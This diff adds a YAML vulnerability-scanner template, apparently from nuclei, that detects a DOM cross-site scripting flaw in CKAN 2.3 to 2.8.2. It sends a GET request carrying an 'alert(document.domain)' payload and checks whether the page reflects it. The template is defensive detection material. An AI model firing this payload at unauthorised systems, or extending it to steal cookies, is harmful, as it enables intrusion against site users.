@@ -1,0 +1,40 @@
+id: ckan-dom-based-xss
+name: CKAN - DOM Cross-Site Scripting
+author: dhiyaneshDk
+severity: high
+description: CKAN contains a cross-site scripting vulnerability in the document object model via the previous version of the jQuery Sparkle library. An attacker can execute arbitrary script and thus steal cookie-based authentication credentials and launch other attacks.
+tags:
+- dom
+- xss
+- vuln
+- nuclei
+references:
+- https://github.com/ckan/ckan/blob/b9e45e2723d4abd70fa72b16ec4a0bebc795c56b/ckan/public/base/javascript/view-filters.js#L27
+- https://security.snyk.io/vuln/SNYK-PYTHON-CKAN-42010
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /?{alert(document.domain)}
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <option value="/en/?{alert(document.domain)}" selected="selected">
+  - type: word
+    words:
+    - ckan 2.3
+    - ckan 2.8.2
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
